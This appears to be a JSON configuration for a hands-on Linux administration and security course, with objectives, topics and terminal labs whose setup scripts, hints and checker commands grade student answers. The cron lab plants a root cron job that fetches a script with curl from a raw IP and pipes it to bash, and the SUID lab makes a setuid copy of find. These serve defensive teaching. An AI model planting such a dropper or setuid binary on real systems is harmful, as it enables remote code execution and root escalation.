@@ -1,0 +1,667 @@
+{
+ "id": "linux-fundamentals",
+ "name": "Linux Fundamentals (hands-on)",
+ "short_name": "Linux",
+ "source": "Objectives written for this tool from the Career \u2014 Linux Study Guide (sessions 1-20). Not a vendor exam.",
+ "style": "Practical Linux administration and security on Ubuntu, Fedora and Arch. Questions should test what a command does or which command fits a task, with realistic terminal scenarios. Use real command names and options exactly; the correct answer must be verifiable by running it.",
+ "exam": {
+  "questions": 40,
+  "minutes": 45,
+  "pbq": 4,
+  "scale": [
+   0,
+   100
+  ],
+  "passing": 80
+ },
+ "domains": {
+  "1": {
+   "name": "Files and the Filesystem",
+   "weight": 20
+  },
+  "2": {
+   "name": "Permissions and Accounts",
+   "weight": 25
+  },
+  "3": {
+   "name": "Text, Pipes and Logs",
+   "weight": 20
+  },
+  "4": {
+   "name": "Networking, Hardening and Crypto",
+   "weight": 15
+  },
+  "5": {
+   "name": "Processes, Packages and Storage",
+   "weight": 10
+  },
+  "6": {
+   "name": "Scripting and Automation",
+   "weight": 10
+  }
+ },
+ "objectives": {
+  "1.1": "Navigate the filesystem hierarchy and use absolute and relative paths.",
+  "1.2": "Create, copy, move and safely delete files using wildcards and quoting.",
+  "1.3": "Find files and view their contents.",
+  "2.1": "Read and set file permissions and ownership.",
+  "2.2": "Manage users, groups and sudo access.",
+  "2.3": "Explain and audit special permissions (SUID, SGID, sticky bit).",
+  "3.1": "Use redirection and pipes to combine commands.",
+  "3.2": "Filter and summarize text with grep, cut, sort, uniq and wc.",
+  "3.3": "Read system and service logs with journalctl and log files.",
+  "4.1": "Inspect interfaces, listening ports, DNS and connectivity.",
+  "4.2": "Audit host firewalls and SSH server hardening.",
+  "4.3": "Use hashing and encryption tools to prove integrity and protect data.",
+  "5.1": "Manage processes, signals and systemd services.",
+  "5.2": "Manage packages, repositories and patching.",
+  "5.3": "Inspect disks, filesystems and mount options.",
+  "6.1": "Write bash scripts with variables, quoting, tests and exit codes.",
+  "6.2": "Use loops, functions and arguments in bash scripts.",
+  "6.3": "Schedule jobs with cron and systemd timers, and hunt for persistence."
+ },
+ "topics": {
+  "1.1": [
+   "/ root of the tree",
+   "/etc configuration",
+   "/var/log logs",
+   "/home user folders",
+   "/tmp scratch",
+   "/proc kernel and process info",
+   "/dev devices",
+   "/usr/bin programs",
+   "absolute vs relative paths",
+   "cd - and cd ~",
+   "hidden dotfiles",
+   "tab completion",
+   "pwd"
+  ],
+  "1.2": [
+   "touch and mkdir -p",
+   "brace expansion",
+   "* ? and [ ] globbing",
+   "the shell expands globs before the command runs",
+   "quoting names with spaces",
+   "cp -r",
+   "mv to rename or move",
+   "rm -v and rm -i",
+   "rm -r",
+   "no trash bin on the command line",
+   "preview with ls before rm"
+  ],
+  "1.3": [
+   "find -name",
+   "find -type f/d",
+   "find -size",
+   "find -mmin and -mtime",
+   "2>/dev/null to hide errors",
+   "cat, less, head, tail",
+   "tail -f",
+   "file command",
+   "wc -l"
+  ],
+  "2.1": [
+   "rwx for owner, group, others",
+   "octal notation 644 600 755 700",
+   "chmod symbolic mode u+x g-w o-rwx",
+   "x on a directory means enter",
+   "chown and chgrp",
+   "umask",
+   "stat",
+   "SSH key file permissions",
+   "discretionary access control"
+  ],
+  "2.2": [
+   "/etc/passwd fields",
+   "/etc/shadow and salted password hashes",
+   "UID 0 is root",
+   "system accounts and nologin shells",
+   "useradd/adduser",
+   "usermod -aG (append)",
+   "groups and id",
+   "sudo and /etc/sudoers.d",
+   "visudo",
+   "passwd -l and chage",
+   "least privilege"
+  ],
+  "2.3": [
+   "SUID runs as the file owner",
+   "SGID on directories",
+   "sticky bit on /tmp",
+   "find / -perm -4000",
+   "SUID baseline and drift",
+   "GTFOBins and privilege escalation",
+   "chmod u-s"
+  ],
+  "3.1": [
+   "stdin, stdout, stderr (0, 1, 2)",
+   "> overwrite vs >> append",
+   "2>&1",
+   "/dev/null",
+   "pipes |",
+   "tee",
+   "heredocs",
+   "sudo tee for root-owned files"
+  ],
+  "3.2": [
+   "grep -i -v -c -n -r -E",
+   "cut -d -f",
+   "sort and sort -n -r",
+   "uniq -c",
+   "sort | uniq -c | sort -rn top-N pattern",
+   "wc -l",
+   "awk '{print $1}'"
+  ],
+  "3.3": [
+   "journalctl -b",
+   "journalctl -p err",
+   "journalctl -u unit",
+   "journalctl --since",
+   "journalctl -f",
+   "_COMM=sudo audit trail",
+   "/var/log/auth.log",
+   "failed SSH logins"
+  ],
+  "4.1": [
+   "ip -br a and ip r",
+   "ss -tulpn",
+   "0.0.0.0 vs 127.0.0.1 listeners",
+   "/etc/services",
+   "dig and resolvectl",
+   "curl -I",
+   "ping, nc -zv, tracepath",
+   "well-known ports"
+  ],
+  "4.2": [
+   "ufw default deny incoming",
+   "firewalld zones",
+   "nftables",
+   "nmap vs ss differences",
+   "sshd -T effective config",
+   "PasswordAuthentication no",
+   "PermitRootLogin no",
+   "IdentitiesOnly in ssh_config"
+  ],
+  "4.3": [
+   "sha256sum and sha256sum -c",
+   "hashing vs encryption",
+   "checksums vs signatures",
+   "gpg --symmetric AES256",
+   "openssl rand",
+   "LUKS and argon2id",
+   "self-signed certificates with openssl"
+  ],
+  "5.1": [
+   "ps aux and top",
+   "pgrep and pkill",
+   "SIGTERM vs SIGKILL",
+   "jobs, fg, bg, &",
+   "systemctl status/stop/disable/mask",
+   "systemd-analyze security",
+   "unneeded services and attack surface"
+  ],
+  "5.2": [
+   "apt list --upgradable",
+   "apt policy",
+   "repo signing keys in /etc/apt/keyrings",
+   "unattended-upgrades",
+   "dnf check-update",
+   "pacman -Syu and partial upgrades",
+   "dpkg -S",
+   "snap and flatpak"
+  ],
+  "5.3": [
+   "lsblk -f",
+   "findmnt",
+   "df -h and du -sh",
+   "/etc/fstab",
+   "nosuid nodev noexec",
+   "loop devices",
+   "smartctl"
+  ],
+  "6.1": [
+   "shebang #!/usr/bin/env bash",
+   "chmod +x and ./script",
+   "variables and quoting",
+   "single vs double quotes",
+   "$? exit codes",
+   "if [ -f ] / [ -d ] / [ -z ]",
+   "set -euo pipefail",
+   "command substitution $( )",
+   "shellcheck"
+  ],
+  "6.2": [
+   "for loops",
+   "while read loops",
+   "$1, $#, \"$@\"",
+   "functions and local",
+   "refusing to run without arguments",
+   "distro detection with command -v"
+  ],
+  "6.3": [
+   "crontab -e and the five fields",
+   "*/5 syntax",
+   "/etc/cron.d and /etc/cron.*",
+   "systemd timers and list-timers",
+   "logger and journalctl -t",
+   "cron and timers as persistence"
+  ]
+ },
+ "resources": [
+  {
+   "name": "Built-in docs",
+   "pointer": "man and --help for each command in objective {objective}"
+  },
+  {
+   "name": "Career \u2014 Linux Study Guide (Drive)",
+   "pointer": "the session that covers objective {objective}"
+  }
+ ],
+ "labs": {
+  "1.1": "Linux Study Guide session 1: walk /etc, /var/log, /proc and /tmp on your desktop; man hier.",
+  "1.2": "Session 2: build ~/linux-lab practice files, delete only .txt files after previewing with ls.",
+  "1.3": "Session 2: find files changed in the last hour under your home folder; find big files with -size.",
+  "2.1": "Session 3: check ~/.ssh permissions on your real machines (700 folder, 600 keys).",
+  "2.2": "Session 4: read /etc/passwd and /etc/shadow on the desktop; create and remove a throwaway user.",
+  "2.3": "Session 5: save a SUID baseline on each of your machines and compare later.",
+  "3.1": "Session 6: practice 2>/dev/null, 2>&1 and tee on real command output.",
+  "3.2": "Session 6: count shells in /etc/passwd with the sort | uniq -c | sort -rn pattern.",
+  "3.3": "Session 6 (real machine only, no container): journalctl -p err -b, journalctl _COMM=sudo --since today, failed SSH logins on the UM590.",
+  "4.1": "Session 7 (real machine): sudo ss -tulpn on the desktop and explain every listener.",
+  "4.2": "Session 8 (real machine, at the keyboard): ufw status verbose, sshd -T audit on the UM590, nmap from Kali.",
+  "4.3": "Session 9: verify an Ubuntu ISO with SHA256SUMS and its GPG signature; luksDump your own disk (read only).",
+  "5.1": "Session 10: list running services on the desktop; systemd-analyze security.",
+  "5.2": "Session 11 (real machines): updates on Ubuntu, Fedora and Arch; find repo signing keys.",
+  "5.3": "Session 12: loop-mount a file-backed disk with nosuid,nodev; read /etc/fstab.",
+  "6.1": "Session 14: hello.sh with set -euo pipefail; run shellcheck.",
+  "6.2": "Session 15: a script that lists users with UID >= 1000 using while read.",
+  "6.3": "Session 16: a user systemd timer for hello.sh; check cron and timers for anything you didn't add."
+ },
+ "terminal_labs": [
+  {
+   "id": "lx-nav",
+   "objective": "1.1",
+   "title": "Find your way around",
+   "minutes": 10,
+   "intro": "Linux has one tree that starts at /. Answers go in ~/answers (one answer per file). Type every command yourself.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/treasure/x/y /home/student/mystery\nf=flag-$RANDOM$RANDOM; echo $f > /home/student/treasure/x/y/.secret; echo $f > /root/.flag\nprintf '#!/bin/bash\\necho hi\\n' > /home/student/mystery/alpha\nprintf 'just some notes\\n' > /home/student/mystery/bravo\nhead -c 512 /usr/bin/ls > /home/student/mystery/charlie\n",
+   "tasks": [
+    {
+     "prompt": "Create the folders ~/linux-lab/a/b/c with ONE command.",
+     "hint": "mkdir has an option that creates parent folders as needed: mkdir -p",
+     "check": "test -d /home/student/linux-lab/a/b/c",
+     "explain": "mkdir -p creates every missing parent and doesn't complain if they exist."
+    },
+    {
+     "prompt": "Write the absolute path of the folder that holds system-wide configuration files into ~/answers/config-dir.txt",
+     "hint": "echo /something > ~/answers/config-dir.txt",
+     "check": "[ \"$(ans config-dir.txt)\" = /etc ]",
+     "explain": "/etc holds configuration; /var/log holds logs; /home holds users' folders."
+    },
+    {
+     "prompt": "A hidden file is somewhere under ~/treasure. Copy it to ~/answers/found.txt",
+     "hint": "Hidden files start with a dot. ls -la shows them; find ~/treasure -name '.*' -type f finds them.",
+     "check": "cmp -s /home/student/answers/found.txt /root/.flag",
+     "explain": "ls hides dotfiles unless you add -a; find sees everything."
+    },
+    {
+     "prompt": "Files in ~/mystery have no extensions. Which one is a shell script? Write just its name into ~/answers/script.txt",
+     "hint": "The file command reads the contents, not the name: file ~/mystery/*",
+     "check": "[ \"$(ans script.txt)\" = alpha ]",
+     "explain": "Linux doesn't trust extensions; file looks at the first bytes (the #! line marks a script)."
+    }
+   ]
+  },
+  {
+   "id": "lx-files",
+   "objective": "1.2",
+   "title": "Wildcards and safe deletion",
+   "minutes": 15,
+   "intro": "Work in ~/work. Habit to build: preview a wildcard with ls, read the list, THEN run rm as a separate command.",
+   "setup": "mkdir -p /home/student/work && cd /home/student/work && touch report1.txt report2.txt report3.txt report4.txt report5.txt notes.md 'my file.txt' image.png keep.log\n",
+   "tasks": [
+    {
+     "prompt": "In ~/work, delete ONLY report1.txt to report5.txt using a wildcard. Preview with ls first, then rm -v.",
+     "hint": "ls report*.txt   then   rm -v report*.txt  (report?.txt also works)",
+     "check": "cd /home/student/work; ! ls report*.txt >/dev/null 2>&1 && [ -e notes.md -o -e notes-old.md ] && [ -e keep.log ] && hist '^ls .*report' && hist '^rm .*report'",
+     "explain": "The shell expands report*.txt before rm runs, so ls shows you exactly what rm will get."
+    },
+    {
+     "prompt": "Rename notes.md to notes-old.md",
+     "hint": "mv is both move and rename.",
+     "check": "cd /home/student/work; [ -e notes-old.md ] && [ ! -e notes.md ]",
+     "explain": "mv old new renames when both are in the same folder."
+    },
+    {
+     "prompt": "Make a folder ~/work/backup and move image.png into it.",
+     "hint": "mkdir backup; mv image.png backup/",
+     "check": "[ -e /home/student/work/backup/image.png ] && [ ! -e /home/student/work/image.png ]",
+     "explain": "A trailing / makes it clear the target is a folder."
+    },
+    {
+     "prompt": "Delete the file named 'my file.txt' (with the space).",
+     "hint": "Quote it: rm -v \"my file.txt\"  or escape the space: my\\ file.txt",
+     "check": "[ ! -e '/home/student/work/my file.txt' ] && [ -e /home/student/work/keep.log ]",
+     "explain": "Without quotes the shell splits it into two names, 'my' and 'file.txt'."
+    }
+   ]
+  },
+  {
+   "id": "lx-find",
+   "objective": "1.3",
+   "title": "Find files and read them",
+   "minutes": 15,
+   "intro": "~/data is a messy folder tree. Use find, wc and friends. Answers go in ~/answers.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/data/a/b /home/student/data/c /home/student/data/log\ntruncate -s 60M /home/student/data/a/b/backup.tar\ntruncate -s 2M /home/student/data/c/small.bin\nfor f in a/app.conf c/db.conf a/b/net.conf; do echo k=v > /home/student/data/$f; done; echo x > /home/student/data/c/readme.txt\nfor i in $(seq 1 137); do echo \"line $i ok\" >> /home/student/data/log/app.log; done\n",
+   "tasks": [
+    {
+     "prompt": "One file under ~/data is bigger than 50 MB. Write its full path into ~/answers/big.txt",
+     "hint": "find ~/data -type f -size +50M",
+     "check": "[ \"$(realpath -m \"$(ans big.txt | sed 's#^~#/home/student#')\")\" = /home/student/data/a/b/backup.tar ]",
+     "explain": "-size +50M means larger than 50 MiB; -type f skips folders."
+    },
+    {
+     "prompt": "Save the list of every .conf file under ~/data (one path per line) into ~/answers/conf.txt",
+     "hint": "find ~/data -name '*.conf' > ~/answers/conf.txt   (quote the pattern so the shell doesn't expand it)",
+     "check": "[ \"$(grep -c '\\.conf$' /home/student/answers/conf.txt)\" = 3 ] && [ \"$(wc -l < /home/student/answers/conf.txt)\" = 3 ]",
+     "explain": "Quoting '*.conf' hands the pattern to find instead of letting the shell expand it in the current folder."
+    },
+    {
+     "prompt": "How many lines are in ~/data/log/app.log? Write only the number into ~/answers/lines.txt",
+     "hint": "wc -l < file prints just the number.",
+     "check": "[ \"$(ans lines.txt)\" = 137 ]",
+     "explain": "wc -l file prints 'count name'; wc -l < file prints only the count."
+    }
+   ]
+  },
+  {
+   "id": "lx-perms",
+   "objective": "2.1",
+   "title": "Permissions: least privilege",
+   "minutes": 15,
+   "intro": "r=4, w=2, x=1, added for owner, group and others. Work in ~/perms.",
+   "setup": "mkdir -p /home/student/perms/private && cd /home/student/perms && echo secret > key.txt && chmod 644 key.txt && chmod 755 private\nprintf '#!/bin/bash\\necho ran > /home/student/perms/ran.txt\\n' > script.sh && chmod 644 script.sh\necho shared > shared.txt\n",
+   "post_setup": "chown root:root /home/student/perms/shared.txt && chmod 600 /home/student/perms/shared.txt\n",
+   "tasks": [
+    {
+     "prompt": "Make ~/perms/key.txt readable and writable by its owner only.",
+     "hint": "chmod 600 key.txt  (6 = 4+2 = rw for owner, 0 for group and others)",
+     "check": "[ \"$(stat -c %a /home/student/perms/key.txt)\" = 600 ]",
+     "explain": "600 is what SSH demands for private keys."
+    },
+    {
+     "prompt": "Make ~/perms/private a folder only you can enter or list.",
+     "hint": "chmod 700 private",
+     "check": "[ \"$(stat -c %a /home/student/perms/private)\" = 700 ]",
+     "explain": "On folders, r = list, x = enter. 700 removes both for everyone else."
+    },
+    {
+     "prompt": "Let only the owner execute ~/perms/script.sh, then run it (./script.sh).",
+     "hint": "chmod u+x script.sh, then ./script.sh",
+     "check": "p=$(stat -c %A /home/student/perms/script.sh); [ \"${p:3:1}\" = x ] && [ \"${p:9:1}\" != x ] && [ -e /home/student/perms/ran.txt ]",
+     "explain": "u+x adds execute for the owner only; ./ is needed because the current folder isn't in PATH."
+    },
+    {
+     "prompt": "~/perms/shared.txt is owned by root. Use sudo to make student its owner, then read it.",
+     "hint": "sudo chown student:student shared.txt",
+     "check": "[ \"$(stat -c %U /home/student/perms/shared.txt)\" = student ]",
+     "explain": "chown needs root; sudo runs one command with root rights after checking /etc/sudoers."
+    }
+   ]
+  },
+  {
+   "id": "lx-users",
+   "objective": "2.2",
+   "title": "Users, groups and sudo",
+   "minutes": 15,
+   "intro": "You have sudo in this box. A group called devs already exists.",
+   "setup": "mkdir -p /home/student/answers\ngroupadd devs\n",
+   "tasks": [
+    {
+     "prompt": "Create a user called labuser with a home folder.",
+     "hint": "sudo useradd -m labuser   (adduser asks questions; useradd -m doesn't)",
+     "check": "id labuser >/dev/null 2>&1 && test -d /home/labuser",
+     "explain": "-m creates /home/labuser. Check with id labuser."
+    },
+    {
+     "prompt": "Add labuser to the group devs.",
+     "hint": "sudo usermod -aG devs labuser",
+     "check": "id -nG labuser | tr ' ' '\\n' | grep -qx devs",
+     "explain": "-a appends; without it -G replaces all extra groups."
+    },
+    {
+     "prompt": "Create a group labgroup and add labuser to it WITHOUT removing devs.",
+     "hint": "sudo groupadd labgroup; sudo usermod -aG labgroup labuser",
+     "check": "g=$(id -nG labuser); echo \"$g\" | grep -qw devs && echo \"$g\" | grep -qw labgroup",
+     "explain": "This is the classic usermod -G mistake: forgetting -a silently drops the user from sudo/docker/etc."
+    },
+    {
+     "prompt": "Lock labuser's password.",
+     "hint": "sudo passwd -l labuser; check with sudo passwd -S labuser",
+     "check": "[ \"$(passwd -S labuser | awk '{print $2}')\" = L ]",
+     "explain": "A locked password puts ! in front of the hash in /etc/shadow."
+    },
+    {
+     "prompt": "Which file holds the password hashes? Write its full path into ~/answers/hashes.txt",
+     "hint": "Not /etc/passwd (world-readable).",
+     "check": "[ \"$(ans hashes.txt)\" = /etc/shadow ]",
+     "explain": "/etc/shadow is root-only; hashes are salted (yescrypt, $y$ on Ubuntu)."
+    }
+   ]
+  },
+  {
+   "id": "lx-special",
+   "objective": "2.3",
+   "title": "SUID hunt and the sticky bit",
+   "minutes": 15,
+   "intro": "An attacker left a SUID copy of a program on this box. Find it and fix it.",
+   "setup": "mkdir -p /home/student/answers\ncp /usr/bin/find /usr/local/bin/helper && chmod 4755 /usr/local/bin/helper\n",
+   "tasks": [
+    {
+     "prompt": "Save the list of all SUID files on the system into ~/answers/suid.txt (hide permission errors).",
+     "hint": "find / -perm -4000 -type f 2>/dev/null > ~/answers/suid.txt",
+     "check": "grep -qx /usr/bin/passwd /home/student/answers/suid.txt && grep -qx /usr/local/bin/helper /home/student/answers/suid.txt",
+     "explain": "-perm -4000 = SUID bit set. Save this as a baseline; a new entry later is a red flag."
+    },
+    {
+     "prompt": "Which entry doesn't belong? Write its path into ~/answers/odd.txt",
+     "hint": "Programs in /usr/local/bin aren't from the distro's packages. ls -l it.",
+     "check": "[ \"$(ans odd.txt)\" = /usr/local/bin/helper ]",
+     "explain": "A SUID copy of find lets anyone run commands as root (see GTFOBins: find -exec)."
+    },
+    {
+     "prompt": "Remove the SUID bit from /usr/local/bin/helper.",
+     "hint": "sudo chmod u-s /usr/local/bin/helper",
+     "check": "[ ! -u /usr/local/bin/helper ]",
+     "explain": "u-s removes SUID. In real life you'd also investigate how it got there."
+    },
+    {
+     "prompt": "Create a shared folder /srv/team that everyone can write to, but where users can't delete each other's files.",
+     "hint": "sudo mkdir -p /srv/team; sudo chmod 1777 /srv/team  (the leading 1 is the sticky bit, like /tmp)",
+     "check": "[ \"$(stat -c %a /srv/team)\" = 1777 ]",
+     "explain": "The sticky bit (t) is why /tmp is safe to share."
+    }
+   ]
+  },
+  {
+   "id": "lx-pipes",
+   "objective": "3.2",
+   "title": "Investigate an auth log with pipes",
+   "minutes": 20,
+   "intro": "~/logs/auth.log is a fake SSH log. Answer with pipelines, not by counting by eye.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/logs; L=/home/student/logs/auth.log; : > $L\nfor i in $(seq 1 23); do echo \"Nov 20 03:1$((i%10)):0$((i%10)) lab sshd[$((1000+i))]: Failed password for root from 203.0.113.50 port $((40000+i)) ssh2\" >> $L; done\nfor i in $(seq 1 7); do echo \"Nov 20 04:2$((i%10)):1$((i%10)) lab sshd[$((2000+i))]: Failed password for invalid user admin from 198.51.100.7 port $((50000+i)) ssh2\" >> $L; done\nfor i in 1 2 3 4; do echo \"Nov 20 05:0$i:00 lab sshd[30$i]: Failed password for alice from 192.0.2.10 port 6000$i ssh2\" >> $L; done\necho 'Nov 20 05:09:00 lab sshd[3999]: Accepted publickey for alice from 192.0.2.10 port 60010 ssh2' >> $L\necho 'Nov 20 06:00:00 lab CRON[4000]: pam_unix(cron:session): session opened for user root' >> $L\n",
+   "tasks": [
+    {
+     "prompt": "How many 'Failed password' lines are there? Write the number into ~/answers/failed.txt",
+     "hint": "grep -c 'Failed password' ~/logs/auth.log",
+     "check": "[ \"$(ans failed.txt)\" = 34 ]",
+     "explain": "grep -c counts matching lines."
+    },
+    {
+     "prompt": "Which IP has the most failed attempts? Write it into ~/answers/top-ip.txt",
+     "hint": "grep 'Failed password' ~/logs/auth.log | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head -1",
+     "check": "[ \"$(ans top-ip.txt)\" = 203.0.113.50 ]",
+     "explain": "sort | uniq -c | sort -rn is the 'top N' pattern; uniq only merges adjacent lines, so sort first."
+    },
+    {
+     "prompt": "Save the unique attacking IPs (one per line, sorted) into ~/answers/ips.txt",
+     "hint": "... | awk '{print $(NF-3)}' | sort -u > ~/answers/ips.txt",
+     "check": "[ \"$(cat /home/student/answers/ips.txt)\" = \"$(printf '192.0.2.10\\n198.51.100.7\\n203.0.113.50')\" ]",
+     "explain": "sort -u = sort + uniq."
+    },
+    {
+     "prompt": "Run ls /etc /nope so that normal output goes to ~/answers/out.txt and errors go to ~/answers/err.txt",
+     "hint": "ls /etc /nope > ~/answers/out.txt 2> ~/answers/err.txt",
+     "check": "grep -q passwd /home/student/answers/out.txt && grep -q nope /home/student/answers/err.txt && ! grep -q nope /home/student/answers/out.txt",
+     "explain": "> is stream 1 (stdout), 2> is stream 2 (stderr). 2>&1 would merge them."
+    }
+   ]
+  },
+  {
+   "id": "lx-net",
+   "objective": "4.1",
+   "title": "Who is listening?",
+   "minutes": 10,
+   "intro": "This box has no network except loopback. Something is listening anyway.",
+   "setup": "mkdir -p /home/student/answers\nsu student -c 'setsid nohup nc -lk 127.0.0.1 8080 >/dev/null 2>&1 &'\nsleep 1\n",
+   "tasks": [
+    {
+     "prompt": "Which TCP port is listening? Write just the number into ~/answers/port.txt",
+     "hint": "ss -tln  (t = TCP, l = listening, n = numbers). Add -p to see the program.",
+     "check": "[ \"$(ans port.txt)\" = 8080 ]",
+     "explain": "ss replaced netstat. -tulpn is the one to remember."
+    },
+    {
+     "prompt": "Which address is it bound to? Write it into ~/answers/bind.txt. Could another machine reach it?",
+     "hint": "Look at the Local Address column.",
+     "check": "[ \"$(ans bind.txt)\" = 127.0.0.1 ]",
+     "explain": "127.0.0.1 is loopback: only this machine. 0.0.0.0 would mean every interface."
+    },
+    {
+     "prompt": "Which service name does /etc/services give for TCP port 3389? Write it into ~/answers/3389.txt",
+     "hint": "grep -w 3389 /etc/services",
+     "check": "[ \"$(ans 3389.txt)\" = ms-wbt-server ]",
+     "explain": "3389 is RDP (ms-wbt-server). Exam ports: 22 SSH, 53 DNS, 443 HTTPS, 636 LDAPS, 3389 RDP, 161 SNMP."
+    }
+   ]
+  },
+  {
+   "id": "lx-crypto",
+   "objective": "4.3",
+   "title": "Hashes, integrity and encryption",
+   "minutes": 15,
+   "intro": "~/downloads has three files and a SHA256SUMS list. One file was tampered with.",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/downloads && cd /home/student/downloads && for f in tool-a.bin tool-b.bin tool-c.bin; do head -c 4096 /dev/urandom > $f; done\nsha256sum tool-a.bin tool-b.bin tool-c.bin > SHA256SUMS && printf 'x' >> tool-b.bin\necho 'top secret plan' > /home/student/secret.txt\n",
+   "tasks": [
+    {
+     "prompt": "Which download fails its checksum? Write its name into ~/answers/tampered.txt",
+     "hint": "cd ~/downloads; sha256sum -c SHA256SUMS",
+     "check": "[ \"$(ans tampered.txt)\" = tool-b.bin ]",
+     "explain": "One changed byte gives a completely different hash. A checksum proves integrity; a GPG signature on the checksum file proves who published it."
+    },
+    {
+     "prompt": "Write only the SHA-256 hash (64 hex characters) of ~/downloads/tool-a.bin into ~/answers/hash.txt",
+     "hint": "sha256sum tool-a.bin | cut -d' ' -f1 > ~/answers/hash.txt",
+     "check": "[ \"$(ans hash.txt)\" = \"$(sha256sum /home/student/downloads/tool-a.bin | cut -d' ' -f1)\" ]",
+     "explain": "cut -d' ' -f1 keeps the first space-separated field."
+    },
+    {
+     "prompt": "Encrypt ~/secret.txt with a passphrase using AES-256 (creates secret.txt.gpg), then delete the plaintext.",
+     "hint": "gpg --symmetric --cipher-algo AES256 secret.txt   then   rm -v secret.txt",
+     "check": "[ -s /home/student/secret.txt.gpg ] && [ ! -e /home/student/secret.txt ] && gpg --batch --list-packets /home/student/secret.txt.gpg 2>&1 | grep -q 'cipher 9'",
+     "explain": "Symmetric = one shared key (here derived from your passphrase). Encryption is reversible; hashing isn't."
+    },
+    {
+     "prompt": "Generate a random 256-bit key as hex into ~/answers/key.txt",
+     "hint": "openssl rand -hex 32 > ~/answers/key.txt   (32 bytes = 256 bits)",
+     "check": "ans key.txt | grep -Eqx '[0-9a-f]{64}'",
+     "explain": "32 random bytes = 64 hex characters."
+    }
+   ]
+  },
+  {
+   "id": "lx-proc",
+   "objective": "5.1",
+   "title": "Find and stop a rogue process",
+   "minutes": 10,
+   "intro": "Something called cryptominer is running as your user.",
+   "setup": "mkdir -p /home/student/answers\ncp /usr/bin/sleep /usr/local/bin/cryptominer\nsu student -c 'setsid nohup /usr/local/bin/cryptominer 99999 >/dev/null 2>&1 &'\nsleep 1\npgrep -x cryptominer > /root/.minerpid\n",
+   "tasks": [
+    {
+     "prompt": "Find the PID of cryptominer and write it into ~/answers/pid.txt",
+     "hint": "pgrep cryptominer   or   ps aux | grep [c]ryptominer",
+     "check": "[ \"$(ans pid.txt)\" = \"$(tr -d '[:space:]' < /root/.minerpid)\" ]",
+     "explain": "pgrep prints matching PIDs. ps aux shows owner, CPU and memory too."
+    },
+    {
+     "prompt": "Stop it politely (SIGTERM, not -9).",
+     "hint": "kill PID   (the default signal is 15, SIGTERM)",
+     "check": "! pgrep -x cryptominer >/dev/null && ! hist 'kill +-9|kill +-KILL|pkill +-9'",
+     "explain": "SIGTERM lets a program clean up; -9 (SIGKILL) can't be caught and can lose data. Use it only when TERM fails."
+    },
+    {
+     "prompt": "Start 'sleep 600' in the background, then list your jobs.",
+     "hint": "sleep 600 &   then   jobs",
+     "check": "pgrep -u student -x sleep >/dev/null && hist '^jobs'",
+     "explain": "& runs it in the background; fg brings it back; Ctrl+Z pauses the foreground job."
+    }
+   ]
+  },
+  {
+   "id": "lx-script",
+   "objective": "6.1",
+   "title": "Your first safe scripts",
+   "minutes": 20,
+   "intro": "Scripts go in ~/bin. Use nano or a heredoc (cat > file <<'EOF' ... EOF).",
+   "setup": "mkdir -p /home/student/answers\nmkdir -p /home/student/bin\n",
+   "tasks": [
+    {
+     "prompt": "Write ~/bin/hello.sh that prints exactly: Hello from lab   and make it executable.",
+     "hint": "First line #!/usr/bin/env bash, then echo \"Hello from lab\". chmod +x ~/bin/hello.sh",
+     "check": "[ -x /home/student/bin/hello.sh ] && [ \"$(su student -c /home/student/bin/hello.sh)\" = 'Hello from lab' ]",
+     "explain": "The shebang picks the interpreter; +x lets you run it directly."
+    },
+    {
+     "prompt": "Write ~/bin/count.sh: given a folder as its first argument, print how many files are in it. With no argument it must print a usage message and exit with a non-zero code.",
+     "hint": "if [ $# -lt 1 ]; then echo \"usage: $0 folder\" >&2; exit 1; fi\nfind \"$1\" -maxdepth 1 -type f | wc -l",
+     "check": "f=/home/student/bin/count.sh; [ -x $f ] && ! su student -c $f >/dev/null 2>&1 && d=$(mktemp -d) && touch $d/a $d/b $d/c && chmod -R a+rx $d && [ \"$(su student -c \"$f $d\" | tr -d ' ')\" = 3 ]",
+     "explain": "$# is the argument count, \"$1\" the first one (quoted so spaces don't break it). exit 1 signals failure to the caller."
+    },
+    {
+     "prompt": "Run ls /nope, then write the exit code it returned into ~/answers/rc.txt",
+     "hint": "ls /nope; echo $? > ~/answers/rc.txt   (must be the very next command)",
+     "check": "[ \"$(ans rc.txt)\" = 2 ]",
+     "explain": "$? holds the last command's exit code: 0 = success, anything else = failure (ls uses 2 for 'serious trouble')."
+    }
+   ]
+  },
+  {
+   "id": "lx-cron",
+   "objective": "6.3",
+   "title": "Cron jobs and persistence",
+   "minutes": 10,
+   "intro": "Attackers love cron for persistence. One was planted on this box.",
+   "setup": "mkdir -p /home/student/answers\necho '*/10 * * * * root curl -s http://198.51.100.9/u.sh | bash' > /etc/cron.d/sysupdate\n",
+   "tasks": [
+    {
+     "prompt": "Add a crontab entry for yourself that runs every 5 minutes: date >> ~/cron.txt",
+     "hint": "crontab -e  (or: (crontab -l 2>/dev/null; echo '*/5 * * * * date >> ~/cron.txt') | crontab -)",
+     "check": "crontab -l -u student 2>/dev/null | grep -Eq '^\\*/5 +\\* +\\* +\\* +\\* +date'",
+     "explain": "Fields: minute hour day-of-month month day-of-week. */5 = every 5."
+    },
+    {
+     "prompt": "Find the planted system cron job. Write its file path into ~/answers/persist.txt",
+     "hint": "ls /etc/cron.d/ /etc/cron.daily/ and read anything you didn't add.",
+     "check": "[ \"$(ans persist.txt)\" = /etc/cron.d/sysupdate ]",
+     "explain": "curl | bash from a raw IP as root is a classic dropper. Check /etc/cron.*, crontabs and systemctl list-timers."
+    },
+    {
+     "prompt": "Remove it.",
+     "hint": "sudo rm -v /etc/cron.d/sysupdate",
+     "check": "[ ! -e /etc/cron.d/sysupdate ]",
+     "explain": "In a real incident you'd preserve it as evidence first (copy + hash), then remove."
+    }
+   ]
+  }
+ ]
+}
